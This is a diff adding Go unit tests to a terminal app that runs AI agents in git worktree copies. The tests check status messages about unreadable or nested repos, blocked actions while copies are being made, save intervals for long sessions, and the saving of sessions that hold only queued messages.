+
+// The person hears what the agents can't see.
+func TestWhatTheCopiesLack(t *testing.T) {
+	b := window(t, 200, 50, 2)
+	b.do(copiesMsg{panes: b.panes, repos: []string{"lib"}, unread: []string{"a", "b", "c", "d"}, err: worktree.ErrNoRepo})
+	b.shows("Empty in the agents' copies, because they are git projects of their own: lib",
+		"Not in the agents' copies, because they can't be read: a, b, c and 1 more")
+}
+
+// While git makes a copy, what is missing in it is not the agent's work.
+func TestCopyThatIsNotReady(t *testing.T) {
+	b := window(t, 200, 50, 2)
+	p := b.panes[0]
+	p.tree = &worktree.Tree{Root: "/gone", Path: "/gone/copy", Branch: "harness/x", Base: "abc"}
+	b.keys("ctrl+]")
+	b.write("u")
+	b.later(answer.Pause)
+	b.keys("down")
+	b.App.Update(press("enter")) // and the copy is never finished
+	for _, key := range []string{"k", "h"} {
+		b.flashText = ""
+		b.keys("ctrl+]")
+		b.write(key)
+		b.shows("One moment, the copies are not ready yet.")
+		if b.dialog != nil {
+			t.Errorf("%s opens %q", key, b.dialog.title)
+		}
+	}
+	if b.count(p) != nil {
+		t.Error("its files are counted")
 	}
 }
 
@@ -876,6 +1563,22 @@ func TestSavedWhileItWorks(t *testing.T) {
 	b.event(0, provider.Text{ID: "1", Delta: ", and more"})
 	if !b.saving {
 		t.Error("only the first part is saved")
+	}
+}
+
+// A long session is saved less often, because every save writes all of it.
+func TestLongSessionsAreSavedLessOften(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	var in time.Duration
+	b.after = func(d time.Duration, _ func() tea.Msg) tea.Cmd { in = d; return nil }
+	for took, want := range map[time.Duration]time.Duration{
+		time.Millisecond: 3 * time.Second, 100 * time.Millisecond: 10 * time.Second, 5 * time.Second: time.Minute,
+	} {
+		b.saving, b.saver.took = false, took
+		b.saveSoon()
+		if in != want {
+			t.Errorf("after %v it waits %v", took, in)
+		}
 	}
 }
 
@@ -1022,6 +1725,18 @@ func TestWaitingMessagesAreSaved(t *testing.T) {
 	}
 	if (&session.Session{Tiles: []session.Tile{{Waiting: []string{"x"}}}}).Worth() != true {
 		t.Error("a session with only a waiting message is thrown away")
+	}
+	// Also when nothing else was said, because the tool was still loading.
+	b = window(t, 120, 40, 1)
+	b.panes[0].sess, b.panes[0].state = nil, starting
+	b.write("the first words")
+	b.keys("enter")
+	id := b.sess.ID
+	if end := strings.Join(b.Close(), "\n"); !strings.Contains(end, "resume "+id) {
+		t.Errorf("the session is not saved: %q", end)
+	}
+	if s, err := session.Load(id); err != nil || !slices.Equal(s.Tiles[0].Waiting, []string{"the first words"}) {
+		t.Errorf("%+v %v", s, err)
 	}
 }
 
